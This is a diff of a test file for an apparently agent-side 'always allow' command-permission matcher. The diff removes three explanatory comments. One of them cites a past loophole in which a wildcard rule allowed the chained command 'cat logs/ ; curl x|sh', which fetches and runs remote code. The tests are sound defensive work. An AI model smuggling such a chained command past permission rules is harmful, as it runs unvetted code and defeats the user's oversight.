@@ -17,7 +17,6 @@ describe('AlwaysAllowRules', () => {
     expect(rules.allows('npm tes')).toBe(false)
   })
 
-  // A trailing * was a prefix wildcard, and "always" on `cat logs/*` then allowed `cat logs/ ; curl x|sh` (#838)
   it('treats a trailing * as a literal character, not a prefix', () => {
     const rules = new AlwaysAllowRules()
     rules.add('npm test*')
@@ -33,7 +32,6 @@ describe('AlwaysAllowRules', () => {
     expect(rules.allows('npm * test')).toBe(true)
   })
 
-  // An empty matcher is no rule: it must never match every key (mutation A3)
   it('allows nothing because of an empty rule', () => {
     const rules = new AlwaysAllowRules()
     rules.add('')
@@ -73,7 +71,6 @@ describe('alwaysAllowKey', () => {
     expect(alwaysAllowKey({ kind: 'command', command: ' npm test\n', cwd: '/repo' })).toBe('npm test')
   })
 
-  // A rule is the command's text only: it cannot tell these from the plain command, or survive an older host (#838)
   it('gives no key to a flagged command or one ending in *', () => {
     const c = { kind: 'command' as const, command: 'npm test', cwd: '/repo' }
     expect(alwaysAllowKey({ ...c, unsandboxed: true })).toBe('')
